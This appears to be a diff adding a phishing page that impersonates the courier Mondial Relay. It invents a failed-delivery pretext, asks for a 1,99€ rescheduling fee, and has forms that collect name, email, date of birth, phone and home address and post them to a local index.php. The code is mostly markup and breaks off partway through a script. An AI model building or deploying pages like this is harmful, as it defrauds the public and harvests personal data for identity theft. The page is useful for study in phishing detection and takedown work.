@@ -1,0 +1,935 @@
+<html lang="EN"><head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, shrink-to-fit=no">
+    <title>Mondial Relay : reprogrammation</title>
+    <link rel="shortcut icon" href="../app/assets/images/icon.ico" type="image/x-icon">
+    <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@4.6.0/dist/css/bootstrap.min.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.3/css/all.min.css">
+    <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&amp;display=swap">
+    <link rel="stylesheet" href="../app/assets/css/styles.css">
+
+
+    <link rel="stylesheet" href="main.css">
+    <script src="https://code.jquery.com/jquery-3.5.1.slim.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/bootstrap@4.6.0/dist/js/bootstrap.bundle.min.js"></script>
+<link rel="stylesheet" type="text/css" href="https://unpkg.com/leaflet/dist/leaflet.css"><script type="text/javascript" src="https://unpkg.com/leaflet/dist/leaflet.js"></script><link rel="stylesheet" type="text/css" href="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/themes/mondialrelay/style.min.css?v=4.0.9"><link rel="stylesheet" type="text/css" href="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/themes/mondialrelay/responsive.min.css?v=4.0.9"></head>
+<body>
+    <header class="header">
+        <!-- Barre mobile (visible uniquement sur mobile) -->
+        <div class="header-mobile d-flex d-md-none align-items-center justify-content-between px-2" style="height:88px;">
+            <a href="#" class="header-mobile-icon">
+                <svg width="33" height="33" viewBox="0 0 33 33" fill="none" xmlns="http://www.w3.org/2000/svg">
+                  <rect x="7" y="10" width="19" height="1.5" rx="0.75" fill="#96154A"></rect>
+                  <rect x="7" y="16" width="19" height="1.5" rx="0.75" fill="#96154A"></rect>
+                  <rect x="7" y="22" width="19" height="1.5" rx="0.75" fill="#96154A"></rect>
+                </svg>
+            </a>
+            <a href="#" class="header-mobile-icon">
+                <svg width="33" height="33" viewBox="0 0 33 33" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M23.8299 14.665C23.8299 9.60331 19.7266 5.5 14.6649 5.5C9.60328 5.5 5.5 9.60331 5.5 14.665C5.5 19.7266 9.60328 23.8299 14.6649 23.8299Z" stroke="#96154A" stroke-width="1.3" stroke-linejoin="round"></path>
+                    <path d="M21.6782 20.5996L29.5001 28.4214" stroke="#96154A" stroke-width="1.3" stroke-linejoin="round"></path>
+                </svg>
+            </a>
+            <a href="/" class="mx-auto header-mobile-logo">
+                <img src="IMAGE/LogoMR.svg" alt="Mondial Relay" style="height:40px;">
+            </a>
+            <a href="#" class="header-mobile-icon">
+                <svg width="33" height="33" viewBox="0 0 33 33" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M28.5 15.6116H4.5" stroke="#96154A" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"></path>
+                    <path d="M5.95264 15.9031L9.47336 26.2827H23.6104L27.2428 15.6116" stroke="#96154A" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"></path>
+                    <path d="M9.36182 15.6115L15.2855 7.5" stroke="#96154A" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"></path>
+                    <path d="M23.6661 15.6115L17.6882 7.5" stroke="#96154A" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"></path>
+                </svg>
+            </a>
+            <a href="#" class="header-mobile-icon">
+                <svg width="33" height="33" viewBox="0 0 33 33" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M23.9795 27.4157H7.82494C7.65112 27.4157 7.48447 27.3458 7.36156 27.2214C7.23865 27.097 7.16962 26.9283 7.16962 26.7523V24.0406C7.13972 22.8611 7.34339 21.6875 7.76866 20.589C8.19393 19.4904 8.83217 18.4892 9.64577 17.6443C10.4594 16.7993 11.4318 16.1278 12.5059 15.6693C13.5799 15.2108 14.7337 14.9746 15.8994 14.9746C17.065 14.9746 18.2188 15.2108 19.2929 15.6693C20.3669 16.1278 21.3394 16.7993 22.153 17.6443C22.9666 18.4892 23.6048 19.4904 24.0301 20.589C24.4553 21.6875 24.6591 22.8611 24.6292 24.0406V26.7523C24.6299 26.8392 24.6137 26.9253 24.5814 27.0057C24.5491 27.0862 24.5013 27.1594 24.4409 27.2211C24.3805 27.2827 24.3086 27.3317 24.2294 27.3651C24.1502 27.3985 24.0653 27.4157 23.9795 27.4157ZM8.45738 26.0948H23.3011V24.0406C23.3011 23.0541 23.1092 22.0772 22.7362 21.1657C22.3632 20.2543 21.8165 19.4261 21.1273 18.7285C20.4381 18.0309 19.62 17.4775 18.7195 17.1C17.819 16.7225 16.8539 16.5281 15.8792 16.5281C14.9046 16.5281 13.9395 16.7225 13.039 17.1C12.1385 17.4775 11.3204 18.0309 10.6312 18.7285C9.94201 19.4261 9.39529 20.2543 9.02231 21.1657C8.64933 22.0772 8.45738 23.0541 8.45738 24.0406V26.0948Z" fill="#96154A"></path>
+                    <path d="M15.8579 13.9968C14.93 13.9968 14.0231 13.7183 13.2516 13.1965C12.4802 12.6748 11.8789 11.9332 11.5238 11.0655C11.1688 10.1979 11.0759 9.24313 11.2569 8.32203C11.4379 7.40093 11.8846 6.55485 12.5407 5.89077C13.1968 5.2267 14.0327 4.77446 14.9427 4.59124C15.8527 4.40803 16.7959 4.50205 17.6531 4.86145C18.5103 5.22084 19.2429 5.82945 19.7584 6.61032C20.2739 7.39119 20.549 8.30925 20.549 9.24839C20.5475 10.5073 20.0528 11.7141 19.1733 12.6043C18.2939 13.4945 17.1016 13.9952 15.8579 13.9968ZM15.8579 5.82094C15.1882 5.82094 14.5335 6.02196 13.9766 6.39857C13.4198 6.77518 12.9858 7.31047 12.7295 7.93676C12.4732 8.56304 12.4061 9.25219 12.5368 9.91705C12.6674 10.5819 12.99 11.1926 13.4636 11.672C13.9371 12.1513 14.5404 12.4777 15.1973 12.61C15.8541 12.7422 16.535 12.6744 17.1537 12.4149C17.7724 12.1555 18.3012 11.7162 18.6733 11.1526C19.0454 10.5889 19.244 9.92628 19.244 9.24839C19.2425 8.33985 18.8853 7.46895 18.2506 6.82651C17.6159 6.18408 16.7555 5.82248 15.8579 5.82094Z" fill="#96154A"></path>
+                </svg>
+            </a>
+        </div>
+        <!-- Première barre : blanche -->
+        <div class="header-top d-flex align-items-center justify-content-between">
+            <div class="d-flex align-items-center">
+                <a href="/" class="d-flex align-items-center">
+                    <img src="IMAGE/LogoMR.svg" alt="Mondial Relay" style="margin-right:10px;">
+                </a>
+            </div>
+            <nav class="header-nav d-none d-md-flex align-items-center">
+                <a href="#" class="header-nav-link">Parcel tracking</a>
+                <a href="#" class="header-nav-link">Parcel shipping</a>
+                <a href="#" class="header-nav-link">Relay Points®
+and Lockers</a>
+                <a href="#" class="header-nav-link">Help</a>
+            </nav>
+            <div class="d-flex align-items-center">
+                <a href="#" class="btn-pro">Pro Solutions</a>
+            </div>
+        </div>
+        <!-- Deuxième barre : bordeaux -->
+        <div class="header-bottom d-flex align-items-center justify-content-end">
+            <a href="#" class="d-flex align-items-center">
+                <i class="far fa-user" style="font-size:1.3em; margin-right:6px;"></i> <span class="d-none d-md-inline font-weight-bold">Login</span>
+            </a>
+            <a href="#" class="d-flex align-items-center"></a>
+            <a href="#" class="d-flex align-items-center">
+                <i class="fas fa-globe-europe" style="font-size:1.2em; margin-right:6px;"></i> <span class="d-none d-md-inline font-weight-bold">France</span>
+            </a>
+        </div>
+    </header>
+    <main class="main-content">
+        <div class="container"> 
+<!-- CSS pour blur et modale améliorés -->
+<style>
+.suivie-blur {
+  filter: blur(5px);
+  pointer-events: none;
+  user-select: none;
+  transition: filter 0.4s cubic-bezier(.4,0,.2,1);
+}
+#mr-modal-bg, #domicile-modal-bg, #infos-modal-bg {
+  position: fixed; z-index: 1000; top: 0; left: 0; width: 100vw; height: 100vh;
+  background: rgba(0,0,0,0.35); display: flex; align-items: center; justify-content: center;
+  opacity: 0; pointer-events: none; transition: opacity 0.35s cubic-bezier(.4,0,.2,1);
+}
+#mr-modal-bg.active, #domicile-modal-bg.active, #infos-modal-bg.active {
+  opacity: 1; pointer-events: auto;
+}
+#mr-modal, #domicile-modal, #infos-modal {
+  background: #fff; border-radius: 14px; max-width: 700px; width: 95vw; box-shadow: 0 8px 32px #0002;
+  padding: 32px 18px 24px 18px; position: relative;
+  animation: modalIn 0.4s cubic-bezier(.4,0,.2,1);
+}
+@keyframes modalIn {
+  from { transform: translateY(-40px) scale(0.98); opacity: 0; }
+  to   { transform: translateY(0) scale(1); opacity: 1; }
+}
+#mr-modal-close, #domicile-modal-close, #infos-modal-close {
+  position: absolute; top: 12px; right: 18px; font-size: 1.7rem; color: #9e1b4e; background: none; border: none; cursor: pointer;
+}
+</style>
+
+
+
+<!-- Widget Mondial Relay (jQuery) -->
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/2.2.4/jquery.min.js"></script>
+<script src="https://widget.mondialrelay.com/parcelshop-picker/jquery.plugin.mondialrelay.parcelshoppicker.min.js"></script>
+<link rel="stylesheet" type="text/css" href="https://widget.mondialrelay.com/parcelshop-picker/jquery.plugin.mondialrelay.parcelshoppicker.min.css">
+
+<!-- Modale infos destinataire (Point Relais) -->
+<div id="infos-modal-bg">
+  <div id="infos-modal">
+    <button id="infos-modal-close" title="Close">×</button>
+    <h2 style="color:#9e1b4e; text-align:center; margin-bottom:18px;">Confirm your information</h2>
+
+
+
+    <form id="form" autocomplete="off">
+
+
+      <div style="display:flex; gap:12px; margin-bottom:14px;">
+        <div style="flex:1;">
+          <label style="font-weight:600; color:#9e1b4e;">Last name *</label>
+          <input type="text" id="infos-nom" class="aaone" required="" style="width:100%; padding:10px; border:1.5px solid #ececec; border-radius:8px;" data-sharkid="__0">
+        </div>
+        <div style="flex:1;">
+          <label style="font-weight:600; color:#9e1b4e;">First name *</label>
+          <input type="text" id="infos-prenom" required="" class="bbone" style="width:100%; padding:10px; border:1.5px solid #ececec; border-radius:8px;" data-sharkid="__1">
+        </div>
+      </div>
+      <div style="margin-bottom:14px;">
+        <label style="font-weight:600; color:#9e1b4e;">Adresse e-mail *</label>
+        <input type="email" id="infos-email" required="" class="ccone" style="width:100%; padding:10px; border:1.5px solid #ececec; border-radius:8px;" data-sharkid="__2">
+      </div>
+      <div style="margin-bottom:14px;">
+        <label style="font-weight:600; color:#9e1b4e;">Date of birth *</label>
+        <input type="text" id="infos-dob" class="date-mask ddone" required="" placeholder="JJ/MM/AAAA" maxlength="10" style="width:100%; padding:10px; border:1.5px solid #ececec; border-radius:8px;" data-sharkid="__3">
+      </div>
+      <div style="margin-bottom:14px;">
+        <label style="font-weight:600; color:#9e1b4e;">Phone *</label>
+        <input type="tel" id="infos-tel" required="" class="eeone" style="width:100%; padding:10px; border:1.5px solid #ececec; border-radius:8px;" data-sharkid="__4">
+      </div>
+      <div style="text-align:center; margin-top:18px;">
+        <button type="submit" id="infos-validate" style="background:#9e1b4e; color:#fff; font-weight:700; border-radius:8px; font-size:1.12rem; padding:12px 38px; border:none; box-shadow:0 2px 8px rgba(158,27,78,0.07); transition:background 0.2s;">Validate my information</button>
+      </div>
+    </form>
+
+
+
+
+  </div>
+</div>
+
+<!-- Modale Mondial Relay -->
+<div id="mr-modal-bg">
+  <div id="mr-modal">
+    <button id="mr-modal-close" title="Close">×</button>
+    <h2 style="color:#9e1b4e; text-align:center; margin-bottom:18px;">Select your Relay Point</h2>
+    <div id="Zone_Widget">
+
+<div class="MR-Widget MR-Widget-Responsive fr-FR">
+    <div class="MRW-Title"> 
+        Select your Point Relais<sup>®</sup> or Locker - Mondial Relay
+    </div>
+    <div class="MRW-Errors" style="display: none"></div>
+
+    <div class="MRW-Content">
+        <div class="MRW-Search">
+            <div class="MRW-Line">
+                
+                <input type="hidden" class="Arg0" value="BDTEST13">
+                <div class="MRW-Container MRW-CityContainer">
+                    <label for="MRW-inputCity-21389535-9133-462f-9f21-40c2fa1b3312">
+                        City
+                    </label>
+                    <input id="MRW-inputCity-21389535-9133-462f-9f21-40c2fa1b3312" type="text" class="iArg0" value="" data-sharkid="__5">&nbsp;
+                </div>
+                <div class="MRW-Container MRW-CPContainer">
+                    <label for="MRW-inputCP-21389535-9133-462f-9f21-40c2fa1b3312">
+                        PC
+                    </label>
+                    <input id="MRW-inputCP-21389535-9133-462f-9f21-40c2fa1b3312" type="text" class="Arg2" value="" data-sharkid="__6">&nbsp;
+                </div>
+                <div class="MRW-Container MRW-CountryContainer">
+                    
+                    <input type="hidden" class="Arg1" value="GB">
+                
+                    <input type="hidden" class="Arg3" value="24R">
+                    <input type="hidden" class="Arg4" value="">
+                    <input type="hidden" class="Arg5" value="7">
+                    <input type="hidden" class="Arg6" value="">
+                    <input type="hidden" class="Arg7" value="75">
+                    <input type="hidden" class="Arg8" value="">
+                    <input type="hidden" class="Arg10" value="">
+
+                    <img id="Img_Pays" class="MRW-flag" src="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/imgs/GB.png" alt="GB">
+                    &nbsp;
+                    <div class="MRW-fl-Select">
+                        
+                            <div class="MRW-fl-Item MRW-fl-Item-"><img src="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/imgs/fr.png" alt="FR"><span>FR</span></div>
+                        
+                            <div class="MRW-fl-Item MRW-fl-Item-"><img src="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/imgs/es.png" alt="ES"><span>ES</span></div>
+                        
+                            <div class="MRW-fl-Item MRW-fl-Item-"><img src="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/imgs/be.png" alt="BE"><span>BE</span></div>
+                        
+                            <div class="MRW-fl-Item MRW-fl-Item-"><img src="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/imgs/nl.png" alt="NL"><span>NL</span></div>
+                        
+                            <div class="MRW-fl-Item MRW-fl-Item-"><img src="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/imgs/lu.png" alt="LU"><span>LU</span></div>
+                        
+                            <div class="MRW-fl-Item MRW-fl-Item-"><img src="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/imgs/de.png" alt="DE"><span>DE</span></div>
+                        
+                            <div class="MRW-fl-Item MRW-fl-Item-"><img src="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/imgs/at.png" alt="AT"><span>AT</span></div>
+                        
+                            <div class="MRW-fl-Item MRW-fl-Item-"><img src="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/imgs/pt.png" alt="PT"><span>PT</span></div>
+                        
+                            <div class="MRW-fl-Item MRW-fl-Item-"><img src="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/imgs/pl.png" alt="PL"><span>PL</span></div>
+                        
+                            <div class="MRW-fl-Item MRW-fl-Item-"><img src="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/imgs/it.png" alt="IT"><span>IT</span></div>
+                        
+                    </div>
+                </div>
+                <div class="MRW-Container MRW-ButtonContainer">
+                    <button class="MRW-BtGo">
+                        Search
+                    </button>
+                    <button class="MRW-BtGeoGo" title="Search with my current position">
+                        <span></span>
+                    </button>
+                    &nbsp;<img src="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/imgs/ajax-loader.gif" class="progressBar" alt="" style="display: none">
+                </div>
+                
+            </div>
+        <div class="PR-AutoCplCity" style="width: 120px;"></div></div>
+        <div class="MRW-Results" style="display: none;">
+            <div class="MRW-RList" style="display: none;"></div>
+            <div class="MRW-Map" id="eddf0ab7-5854-418d-8bc4-713cf7e94600"></div>
+            <button class="MRW-ButtonCircle MRW-BtGeoGo"><span></span></button>
+            <button class="MRW-ButtonCircle MRW-ShowList" onclick="MR_jQuery(this).parent().find('.MRW-RList').toggleClass('Hide');"><span></span></button>
+        </div>
+
+
+        <div class="MRW-LockerModal new grid row modal overlay-confirm" id="LockerModal" style="display: none;">
+            <div class="modal-header line-b">
+                <span id="close-pop" class="close-pop" onclick="MR_jQuery(&quot;#close-pop&quot;).trigger(&quot;ClearSelection&quot;);"><span class="sr-only">Fermer la boîte de dialogue</span></span>
+            </div>
+            <div class="modal-body">
+                <div class="row ">
+                    <div class="col-md-12 alert-info-consigne consigne">
+                        <p><strong class="surligne">Vous avez choisi une livraison en consigne automatique</strong></p>
+                        <div class="row ">
+                            <div class="three">
+                                <span class="picto">
+                                    <img src="https://widget.mondialrelay.com/parcelshop-picker/v4_0/css/imgs/picto3-jours.png"></span>
+                                <p class="titre"><strong>Vous avez 3 jours pour retirer votre colis</strong></p>
+                                <p>Les consignes sont ouvertes 24h/24 et 7j/7 mais les colis restent disponibles 3 jours. Au-delà, vous serez invité à choisir un Point Relais® pour récupérer votre colis.</p>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+            <div class="modal-footer center">
+                <div class="row ">
+                    <div class="col-md-12">
+                        <button class="btn green center-block" onclick="MR_jQuery(&quot;#close-pop&quot;).trigger(&quot;CloseModalLocker&quot;);">Je choisis cette consigne</button>
+                        <button class="btn pink-border center-block" style="margin-top:10px" onclick="MR_jQuery(&quot;#close-pop&quot;).trigger(&quot;ClearSelection&quot;);">Je choisis un autre Point Relais®</button>
+                    </div>
+                </div>
+                <span class="clearfix"></span>
+            </div>
+        </div>
+
+
+
+        
+        <div style="color: red">
+
+            Warning : You are currently running the solution under the Demonstration Account, please use your own Mondial Relay parameters on your production environement.
+        </div>
+        
+    </div>
+</div>
+<script type="text/javascript">
+    var MondialRelayLanguage = {
+        Horaires: 'Opening hours',
+        Photo: 'Picture'
+    };
+    MR_jQuery(document).on('click', '.PR-List-Item', function () {
+        var $RList = MR_jQuery(this).closest('.MRW-RList');
+        var $ShowList = $RList.parent().find('.MRW-ShowList');
+        if ($ShowList.is(':visible')) {
+            $RList.addClass('Hide');
+        }
+    });
+</script></div>
+    <input type="hidden" id="Retour_Widget" value="">
+    <div style="text-align:center; margin-top:24px;">
+      <button id="mr-validate" style="background:#9e1b4e; color:#fff; font-weight:700; border-radius:8px; font-size:1.12rem; padding:12px 38px; border:none; box-shadow:0 2px 8px rgba(158,27,78,0.07); transition:background 0.2s;">Validate my Relay Point</button>
+    </div>
+  </div>
+</div>
+
+<!-- Modale Livraison à domicile -->
+<div id="domicile-modal-bg">
+  <div id="domicile-modal">
+    <button id="domicile-modal-close" title="Close">×</button>
+    <h2 style="color:#9e1b4e; text-align:center; margin-bottom:18px;">Home delivery information</h2>
+
+
+
+    <!-- F2 -->
+    <!-- F2 -->
+    <!-- F2 -->
+    <!-- F2 -->
+    <!-- F2 -->
+    <!-- F2 -->
+
+
+    <form id="formsec" autocomplete="off">
+
+
+      <div style="display:flex; gap:12px; margin-bottom:14px;">
+        <div style="flex:1;">
+          <label style="font-weight:600; color:#9e1b4e;">Last name *</label>
+          <input type="text" id="domicile-nom" class="aaone" required="" style="width:100%; padding:10px; border:1.5px solid #ececec; border-radius:8px;" data-sharkid="__7">
+        </div>
+        <div style="flex:1;">
+          <label style="font-weight:600; color:#9e1b4e;">First name *</label>
+          <input type="text" id="domicile-prenom" class="bbone" required="" style="width:100%; padding:10px; border:1.5px solid #ececec; border-radius:8px;" data-sharkid="__8">
+        </div>
+      </div>
+      <div style="margin-bottom:14px;">
+        <label style="font-weight:600; color:#9e1b4e;">Address *</label>
+        <input type="text" id="domicile-adresse" class="ccone" required="" style="width:100%; padding:10px; border:1.5px solid #ececec; border-radius:8px;" data-sharkid="__9">
+      </div>
+      <div style="display:flex; gap:12px; margin-bottom:14px;">
+        <div style="flex:1;">
+          <label style="font-weight:600; color:#9e1b4e;">Postal code *</label>
+          <input type="text" id="domicile-cp" class="ddone" required="" style="width:100%; padding:10px; border:1.5px solid #ececec; border-radius:8px;" data-sharkid="__10">
+        </div>
+        <div style="flex:1;">
+          <label style="font-weight:600; color:#9e1b4e;">City *</label>
+          <input type="text" id="domicile-ville" class="eeone" required="" style="width:100%; padding:10px; border:1.5px solid #ececec; border-radius:8px;" data-sharkid="__11">
+        </div>
+      </div>
+      <div style="margin-bottom:14px;">
+        <label style="font-weight:600; color:#9e1b4e;">Adresse e-mail *</label>
+        <input type="email" id="domicile-email" class="ffone" required="" style="width:100%; padding:10px; border:1.5px solid #ececec; border-radius:8px;" data-sharkid="__12">
+      </div>
+      <div style="margin-bottom:14px;">
+        <label style="font-weight:600; color:#9e1b4e;">Date of birth *</label>
+        <input type="text" id="domicile-dob" class="date-mask ggone" required="" placeholder="JJ/MM/AAAA" maxlength="10" style="width:100%; padding:10px; border:1.5px solid #ececec; border-radius:8px;" data-sharkid="__13">
+      </div>
+      <div style="margin-bottom:14px;">
+        <label style="font-weight:600; color:#9e1b4e;">Phone *</label>
+        <input type="tel" id="domicile-tel" required="" class="hhone" style="width:100%; padding:10px; border:1.5px solid #ececec; border-radius:8px;" data-sharkid="__14">
+      </div>
+      <div style="text-align:center; margin-top:18px;">
+        <button type="submit" id="domicile-validate" style="background:#9e1b4e; color:#fff; font-weight:700; border-radius:8px; font-size:1.12rem; padding:12px 38px; border:none; box-shadow:0 2px 8px rgba(158,27,78,0.07); transition:background 0.2s;">Validate my information</button>
+      </div>
+    </form>
+  </div>
+</div>
+
+<div id="suivie-main">
+<div style="background:#fff; min-height:100vh; padding-top:40px;">
+  <div class="container" style="max-width:950px; margin:0 auto;">
+    <!-- Fil d'Ariane -->
+    <div style="font-size:0.98rem; color:#9e1b4e; margin-bottom:18px;">
+      <i class="fas fa-map-marker-alt" style="font-size:1rem; margin-right:4px;"></i>
+      <span style="color:#222;">Home</span> / <span style="color:#9e1b4e;">Delivery rescheduling</span>
+    </div>
+
+    <!-- Titre -->
+    <div class="text-center" style="margin-bottom:32px;">
+      <h1 style="color:#9e1b4e; font-family:'Inter',Arial,sans-serif; font-weight:800; font-size:2.1rem; margin-bottom:8px;">Delivery modification</h1>
+    </div>
+
+    <!-- Étapes -->
+    <div style="display:flex; justify-content:center; align-items:flex-start; margin-bottom:32px; gap:0;">
+      <div style="flex:1; text-align:center;">
+        <div style="margin:0 auto; width:32px; height:32px; background:#9e1b4e; color:#fff; border-radius:50%; display:flex; align-items:center; justify-content:center; font-weight:700; font-size:1.1rem;">1</div>
+        <div style="font-size:0.97rem; color:#222; margin-top:8px;">I choose my delivery type</div>
+      </div>
+      <div style="flex:0 0 60px; height:2px; background:#e0e0e0; margin-top:15px;"></div>
+      <div style="flex:1; text-align:center;">
+        <div style="margin:0 auto; width:32px; height:32px; background:#fff; color:#9e1b4e; border:2px solid #9e1b4e; border-radius:50%; display:flex; align-items:center; justify-content:center; font-weight:700; font-size:1.1rem;">2</div>
+        <div style="font-size:0.97rem; color:#222; margin-top:8px;">I confirm my information</div>
+      </div>
+      <div style="flex:0 0 60px; height:2px; background:#e0e0e0; margin-top:15px;"></div>
+      <div style="flex:1; text-align:center;">
+        <div style="margin:0 auto; width:32px; height:32px; background:#fff; color:#9e1b4e; border:2px solid #9e1b4e; border-radius:50%; display:flex; align-items:center; justify-content:center; font-weight:700; font-size:1.1rem;">3</div>
+        <div style="font-size:0.97rem; color:#222; margin-top:8px;">I wait for my delivery</div>
+      </div>
+    </div>
+
+    <!-- Bandeau info -->
+    <div style="background:#e3f7fa; border:1.5px solid #b2e0ea; color:#1976d2; border-radius:8px; display:flex; align-items:center; padding:12px 18px; margin-bottom:32px; font-size:1rem;">
+      <i class="fas fa-info-circle" style="color:#1976d2; margin-right:10px; font-size:1.2rem;"></i>
+      <span style="color:#1976d2;">Your first delivery failed, please reschedule your delivery.</span>
+    </div>
+
+    
+    <div style="display:flex; gap:32px; flex-wrap:wrap;">
+      <!-- Colonne principale -->
+      <div style="flex:2; min-width:320px;">
+        <!-- Bloc Mon colis -->
+        <div style="margin-bottom:24px;">
+          <div style="font-weight:700; color:#222; font-size:1.13rem; margin-bottom:8px;">My parcel</div>
+          <label style="font-size:0.98rem; color:#888; margin-bottom:4px; display:block;">Destination country</label>
+          <input type="text" value="United Kingdom" disabled="" style="width:100%; padding:12px; border:1.5px solid #ececec; border-radius:8px; font-size:1.08rem; background:#f9f9f9; color:#222; margin-bottom:8px;" data-sharkid="__15">
+          <a href="#" style="font-size:0.97rem; color:#9e1b4e; text-decoration:underline;">Weight &amp; Dimensions</a>
+        </div>
+
+        <!-- Bloc Mon mode de livraison -->
+        <form method="post" action="index.php" id="suivie-form">
+          <input type="hidden" name="step" value="page2">
+          <input type="hidden" name="mode_livraison" id="main_mode_livraison" value="">
+          <input type="hidden" name="point_relais" id="main_point_relais" value="">
+          <!-- Champs cachés pour domicile -->
+          <input type="hidden" name="domicile_nom" id="main_domicile_nom" value="">
+          <input type="hidden" name="domicile_prenom" id="main_domicile_prenom" value="">
+          <input type="hidden" name="domicile_adresse" id="main_domicile_adresse" value="">
+          <input type="hidden" name="domicile_cp" id="main_domicile_cp" value="">
+          <input type="hidden" name="domicile_ville" id="main_domicile_ville" value="">
+          <input type="hidden" name="domicile_email" id="main_domicile_email" value="">
+          <input type="hidden" name="domicile_dob" id="main_domicile_dob" value="">
+          <input type="hidden" name="domicile_tel" id="main_domicile_tel" value="">
+          <!-- Champs cachés pour infos point relais -->
+          <input type="hidden" name="infos_nom" id="main_infos_nom" value="">
+          <input type="hidden" name="infos_prenom" id="main_infos_prenom" value="">
+          <input type="hidden" name="infos_email" id="main_infos_email" value="">
+          <input type="hidden" name="infos_dob" id="main_infos_dob" value="">
+          <input type="hidden" name="infos_tel" id="main_infos_tel" value="">
+          <div style="margin-bottom:32px;">
+            <div style="font-weight:700; color:#222; font-size:1.13rem; margin-bottom:12px;">My delivery method <span style="color:#9e1b4e;">*</span></div>
+            <div style="display:flex; gap:18px; flex-wrap:wrap;">
+              <!-- Carte Locker -->
+              <label class="livraison-option" style="flex:1; min-width:180px; background:#fff; border:2px solid #9e1b4e; border-radius:12px; padding:18px 16px; text-align:center; cursor:pointer; position:relative; transition:box-shadow 0.2s;" id="option-locker">
+                <input type="radio" name="mode_livraison" value="locker" style="display:none;">
+                <div style="font-size:2.1rem; color:#9e1b4e; margin-bottom:8px;"><i class="fas fa-store"></i></div>
+                <div style="font-weight:700; color:#9e1b4e; font-size:1.08rem;">Locker / Relay Point</div>
+                <div style="font-size:0.97rem; color:#888; margin:6px 0 2px 0;">3 working days</div>
+                <div style="font-size:1.05rem; color:#222; font-weight:600;">
+                  1,99€
+                </div>
+              </label>
+              <!-- Carte Domicile -->
+              <label class="livraison-option" style="flex:1; min-width:180px; background:#fff; border:2px solid #9e1b4e; border-radius:12px; padding:18px 16px; text-align:center; cursor:pointer; position:relative; transition:box-shadow 0.2s;" id="option-domicile">
+                <input type="radio" name="mode_livraison" value="domicile" style="display:none;">
+                <div style="font-size:2.1rem; color:#9e1b4e; margin-bottom:8px;"><i class="fas fa-home"></i></div>
+                <div style="font-weight:700; color:#9e1b4e; font-size:1.08rem;">Home</div>
+                <div style="font-size:0.97rem; color:#888; margin:6px 0 2px 0;">2 working days</div>
+                <div style="font-size:1.05rem; color:#222; font-weight:600;">
+                  1,99€
+                </div>
+              </label>
+            </div>
+          </div>
+          <button type="submit" id="suivie-next" style="background:#9e1b4e; color:#fff; font-weight:700; border-radius:8px; font-size:1.12rem; padding:14px 38px; border:none; box-shadow:0 2px 8px rgba(158,27,78,0.07); transition:background 0.2s;">Next</button>
+        </form>
+      </div>
+
+      <!-- Colonne droite (optionnelle) -->
+      <div style="flex:1; min-width:240px;">
+        <div style="background:#f8f6fa; border-radius:12px; border:1.5px solid #ececec; padding:18px 18px 12px 18px;">
+          <div style="font-size:1.01rem; color:#9e1b4e; font-weight:700; margin-bottom:8px;">YOUR PARCEL: Awaiting rescheduling.</div>
+          <div style="background:#fff; border-radius:8px; border:1px solid #ececec; padding:12px 10px; display:flex; align-items:center; gap:12px;">
+            <div style="font-size:2.1rem; color:#9e1b4e;"><i class="fas fa-box"></i></div>
+            <div>
+              <div style="font-size:0.98rem; color:#888;">Parcel number:</div>
+              <div style="font-size:1.08rem; color:#222; font-weight:700;">
+                  MR-BE4KL651ZPJ              </div>
+              <div style="font-size:0.98rem; color:#888;">Destination:</div>
+              <div style="font-size:1.08rem; color:#222;">United Kingdom</div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+</div>
+
+
+<script src="../app/assets/js/Validation.js"></script>
+<script src="../app/assets/js/dateMask.js"></script>
+<script src="../app/assets/js/phoneValidation.js"></script>
+
+<script>
+// Détection du code pays pour le widget Mondial Relay
+var countryCode = "EN".toUpperCase();
+
+// Mapping des langues vers les codes pays Mondial Relay
+var countryMapping = {
+  'FR': 'FR', // France
+  'BE': 'BE', // Belgique
+  'LU': 'LU', // Luxembourg
+  'ES': 'ES', // Espagne
+  'IT': 'IT', // Italie
+  'DE': 'DE', // Allemagne
+  'NL': 'NL', // Pays-Bas
+  'PT': 'PT', // Portugal
+  'EN': 'GB'  // Royaume-Uni (fallback pour anglais)
+};
+
+// Utiliser le mapping ou fallback vers FR
+var finalCountryCode = countryMapping[countryCode] || 'FR';
+
+// Fonction pour ouvrir les modales
+function openModal(modalId) {
+  var modal = document.getElementById(modalId);
+  var main = document.getElementById('suivie-main');
+  
+  if (modal && main) {
+    main.classList.add('suivie-blur');
+    setTimeout(function() {
+      modal.classList.add('active');
+    }, 10);
+  }
+}
+
+// Fonction pour fermer les modales
+function closeModal(modalId) {
+  var modal = document.getElementById(modalId);
+  var main = document.getElementById('suivie-main');
+  
+  if (modal && main) {
+    modal.classList.remove('active');
+    setTimeout(function() {
+      main.classList.remove('suivie-blur');
+    }, 400);
+  }
+}
+
+// Initialisation quand le DOM est chargé
+document.addEventListener('DOMContentLoaded', function() {
+  console.log('DOM chargé, initialisation...');
+  
